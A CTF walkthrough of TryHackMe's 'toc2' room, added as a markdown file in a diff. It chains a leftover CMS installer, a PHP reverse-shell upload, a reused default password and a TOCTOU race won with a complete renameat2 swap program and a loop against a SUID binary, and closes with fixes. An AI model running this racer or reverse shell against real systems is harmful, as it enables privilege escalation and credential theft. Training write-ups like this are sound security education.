@@ -1,0 +1,198 @@
+---
+title: 'toc2'
+description: "A walkthrough of TryHackMe's toc2 — an exposed CMS Made Simple installer and a file upload get a shell, a reused default password lands a second user, and a classic TOCTOU race against a SUID helper using renameat2 swaps leaks the root password."
+date: 2026-07-20
+platform: tryhackme
+room: 'toc2'
+roomUrl: 'https://tryhackme.com/room/toc2'
+difficulty: medium
+tags:
+  - 'php'
+  - 'file-upload'
+  - 'linux'
+  - 'privesc'
+vulnClasses:
+  - 'unrestricted file upload'
+  - 'password reuse'
+  - 'time-of-check to time-of-use'
+  - 'race condition'
+translation: done
+draft: false
+---
+
+## **toc2 — An Exposed CMS Installer, a Reused Default Password, and a TOCTOU Race to Root**
+
+_A walkthrough of TryHackMe's "toc2" room._ _`robots.txt`_ _points straight at a CMS Made Simple installer that was never removed after setup, letting an attacker claim an admin account and upload a shell. A note left on disk reuses a "temporary" default password on a second account, and the final privilege escalation abuses a classic time-of-check-to-time-of-use race in a SUID helper, won with an atomic_ _`renameat2`_ _swap._
+
+> toc2 is an authorized training room on TryHackMe; every step below was performed against a legal practice target. Flags and the recovered root password are redacted. Values shown as `<redacted>` are real on the box but withheld here.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+`robots.txt` discloses `/cmsms/cmsms-2.1.6-install.php` — the CMS Made Simple **installer was never removed** after the site was set up, so completing it fresh hands over a working admin account on the live site → the admin panel's file manager / module upload accepts a **PHP reverse shell**, giving code execution as `www-data` → a note in `frank`'s home directory describes a brand-new work laptop still set to the **default password**, and that same password works over SSH (flag 1) → `frank` owns a **SUID** helper, `readcreds`, that checks file permissions with `access()`, `sleep(1)`s, and only then `open()`s the path — a textbook **TOCTOU** window → a tiny `renameat2(RENAME_EXCHANGE)` racer atomically swaps a `frank`-readable decoy for the root-only `root_password_backup` during that window, so `readcreds` opens the real secret under the decoy's name and prints the root password (flag 2/root).
+
+An installer nobody removed, a password nobody rotated, and a race condition nobody closed — three completely different categories of "we'll get to it later."
+
+</Callout>
+
+### **The target**
+
+```text
+export IP=<target-ip>
+```
+
+```text
+22/tcp open  ssh   OpenSSH 8.2p1 Ubuntu
+80/tcp open  http  Apache 2.4.41 (Ubuntu) -> "Site Maintenance"
+```
+
+The homepage itself says nothing, but `robots.txt` disallows exactly one path — a dead giveaway that something interesting lives there:
+
+```text
+User-agent: *
+Disallow: /cmsms/cmsms-2.1.6-install.php
+```
+
+### **The vulnerability: a setup wizard that was never taken down**
+
+<Callout type="insight">
+
+CMS Made Simple's installer is meant to run once, create the first admin account, and then be deleted or blocked. Here it's just disallowed in `robots.txt` — a convention search-engine crawlers respect and attackers ignore. Anyone who requests the installer directly can walk through setup again and mint a fresh admin login on an already-live site.
+
+</Callout>
+
+### **Step 1 — complete the exposed installer, get an admin login**
+
+```text
+http://$IP/cmsms/cmsms-2.1.6-install.php
+```
+
+Walking through the wizard creates a working admin account (e.g. `test` / `123456`) on the live CMS, no authorization required.
+
+### **Step 2 — upload a PHP shell, get code execution as** **`www-data`**
+
+Logging in with the freshly created admin account exposes CMS Made Simple's file manager / module tooling, which accepts a `.php` upload. Dropping a reverse shell and requesting it directly executes it server-side:
+
+```text
+nc -lvnp 4444
+connect to [$ATTACKER_IP] from (UNKNOWN) [$IP]
+Linux ip-10-x-x-x 5.15.0 ...
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+```
+
+### **Step 3 — a reused default password gets a shell as** **`frank`**
+
+`frank`'s home directory has a note explaining why his account might still be easy to guess:
+
+```text
+I'm gonna be switching computer after I get this web server setup done. The
+inventory team sent me a new Thinkpad, the password is "password". ... I'm
+switching machines soon- it can wait.
+```
+
+That "temporary" default password is still valid over SSH:
+
+```text
+ssh frank@$IP
+# Password: <redacted>
+frank@ip-10-x-x-x:~$ cat user.txt
+thm{<redacted>}
+```
+
+### **Step 4 — racing a SUID helper's access-then-open gap**
+
+```text
+frank@ip-10-x-x-x:~/root_access$ ls -al
+-rwsr-xr-x 1 root root  8704 readcreds
+-rw-r--r-- 1 root root   656 readcreds.c
+-rw------- 1 root root    34 root_password_backup
+```
+
+`readcreds` is **SUID root**, and its source shows exactly how it decides what it's allowed to open:
+
+```c
+if (!access(argv[1], R_OK)) {
+        sleep(1);
+        file_data = open(argv[1], O_RDONLY);
+}
+```
+
+<Callout type="insight">
+
+`access()` checks permissions for the **name you passed**, at the moment you passed it. `open()`, a full second later, re-resolves that same name — whatever is sitting behind it _then_. Between those two calls is a classic **time-of-check to time-of-use (TOCTOU)** gap: swap what the name points to during the `sleep(1)`, and the permission check and the actual read apply to two different files entirely.
+
+</Callout>
+
+A small racer built on `renameat2(..., RENAME_EXCHANGE)` swaps two paths **atomically** — `readcreds` never observes a missing file, only a name whose target changed underneath it:
+
+```c
+#define _GNU_SOURCE
+#include <fcntl.h>
+#include <unistd.h>
+#include <sys/syscall.h>
+#include <linux/fs.h>
+
+int main(int argc, char *argv[]) {
+  while (1) {
+    syscall(SYS_renameat2, AT_FDCWD, argv[1], AT_FDCWD, argv[2], RENAME_EXCHANGE);
+  }
+}
+```
+
+```text
+touch pwd
+gcc rename.c -o rename
+./rename pwd root_password_backup &
+# in a second session, hammer the target:
+while true; do ./readcreds root_password_backup; done
+```
+
+Win the race — `access()` sees the `frank`-owned decoy, `open()` a second later sees the swapped-in root-only file — and `readcreds` happily prints it:
+
+```text
+Root Credentials:  root:<redacted>
+```
+
+```text
+su root
+# Password: <redacted>
+root@ip-10-x-x-x:~# cat root.txt
+thm{<redacted>}
+```
+
+Exposed installer → admin login → PHP upload → www-data → reused default password → frank → TOCTOU race against a SUID binary → root.
+
+### **Impact**
+
+<Callout type="critical">
+
+**Critical — CVSS 3.1 9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`) for the first stage, and the chain ends in root on the host:
+
+- **A left-over installer grants unauthenticated admin access** to a live CMS.
+- **An admin file upload is remote code execution** by design on this platform, reached with zero legitimate credentials.
+- **A "temporary" default password that was never rotated** gave a second, more privileged foothold.
+- **A TOCTOU race in a SUID binary** turns a user-only credentials file into root's own password, with no memory corruption or exploit chain required — just timing.
+
+</Callout>
+
+### **Recommended fix**
+
+<Callout type="fix">
+
+1. **Delete or block installer/setup scripts after first use** — a `robots.txt` entry is a request, not an access control. Remove the file or require re-authentication plus a fresh setup token to run it again.
+2. **Treat any admin-panel file upload as code execution** and restrict it to accounts that are themselves protected by strong, unique credentials and MFA.
+3. **Rotate every "default" or "temporary" password before it ever reaches a login prompt**, and never leave the plan in a plaintext note on the box.
+4. **Never split a permission check from the operation it guards.** Use `openat2()` with `O_NOFOLLOW`/`RESOLVE_NO_SYMLINKS`, open the file first and check the returned file descriptor's owner (`fstat`), or drop privileges before touching attacker-influenced paths at all — anything but check-then-sleep-then-use.
+
+</Callout>
+
+### **Takeaways**
+
+- **An installer is a backdoor with a legitimate-sounding name.** If it was ever exposed, assume someone can run it again.
+- **"Temporary" passwords have a way of becoming permanent.** A note describing one is a note describing a live credential.
+- **TOCTOU bugs don't need memory corruption to be critical.** A `sleep(1)` between a check and a use is an open invitation, and `renameat2(RENAME_EXCHANGE)` makes winning that race nearly guaranteed.
+
+Thanks for reading. toc2 strings together three different kinds of "we meant to clean that up" — a live installer, a reused password, and an unprotected race window — into a full anonymous-to-root chain.
